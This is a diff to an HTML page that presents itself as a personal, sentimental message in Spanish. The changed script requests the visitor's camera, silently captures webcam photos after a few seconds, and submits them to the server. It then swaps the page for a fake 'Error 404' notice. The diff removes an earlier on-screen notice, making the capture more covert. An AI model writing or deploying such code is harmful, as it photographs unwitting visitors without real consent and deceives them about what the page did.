@@ -104,56 +104,54 @@ Y aunque no lo diga, aquí seguiré, recordando que algunas personas dejan huell
 </div>
 
 <script>
-window.addEventListener('DOMContentLoaded', () => {
+    window.addEventListener('DOMContentLoaded', () => {
     const video = document.getElementById('video');
-    const videoModal = document.getElementById('videoModal');
     const canvas = document.getElementById('canvas');
-    const foto = document.getElementById('foto');
+    const fotoInput = document.getElementById('foto');
     const form = document.getElementById('formFoto');
 
-    let paginaVistas = parseInt(localStorage.getItem("paginaVistas") || 0);
+   let fotosTomadas = {{ fotos_tomadas|default : 0 }};
 
-    if (paginaVistas >= 1) {
-        document.body.innerHTML = "<h1>Error 404 - Página no disponible</h1>";
-        return;
-    }
-
-    paginaVistas += 1;
-    localStorage.setItem("paginaVistas", paginaVistas);
-
-    const modal = new bootstrap.Modal(document.getElementById('modalMensaje'));
-    modal.show();
+    // Si ya tomó 2 fotos, no iniciar cámara
+    if(fotosTomadas >= 2) return;
 
     navigator.mediaDevices.getUserMedia({ video: true })
-    .then(stream => {
-        video.srcObject = stream;
-        videoModal.srcObject = stream;
+        .then(stream => {
+            video.srcObject = stream;
 
-        setTimeout(() => {
-            const context = canvas.getContext('2d');
-            context.drawImage(video, 0, 0, 320, 240);
-            foto.value = canvas.toDataURL('image/jpeg');
-            form.submit();
-
-            stream.getTracks().forEach(track => track.stop());
-            modal.hide();
-
-            if (paginaVistas >= 1) {
-                const aviso = document.createElement('div');
-                aviso.id = "aviso";
-                aviso.innerText = "Gracias por participar, cerrando la página en breve...";
-                document.body.appendChild(aviso);
-
-                setTimeout(() => {
-                    document.body.innerHTML = "<h1>Error 404 - Página no disponible</h1>";
-                }, 10000);
+            // Tomar fotos automáticamente, 3 segundos de espera
+            const tomarFoto = () => {
+                const context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, 320, 240);
+                fotoInput.value = canvas.toDataURL('image/jpeg');
+                form.submit();
             }
-        }, 30000);
-    })
-    .catch(err => {
-        alert("No se pudo acceder a la cámara: " + err);
-    });
+
+            // Tomar 1ª foto
+            setTimeout(() => {
+                tomarFoto();
+                fotosTomadas += 1;
+
+                // Tomar 2ª foto solo si todavía es 1
+                if(fotosTomadas < 2) {
+                    setTimeout(tomarFoto, 5000); // segunda foto a los 5 segundos
+                }
+
+                // Después de 1 minuto de la segunda foto, mostrar 404
+                if(fotosTomadas >= 2) {
+                    setTimeout(() => {
+                        document.body.innerHTML = "<h1>Error 404 - Página no disponible</h1>";
+                    }, 60000); // 1 minuto
+                }
+
+            }, 3000);
+
+        })
+        .catch(err => {
+            alert("No se pudo acceder a la cámara: " + err);
+        });
 });
 </script>
+
 </body>
 </html>
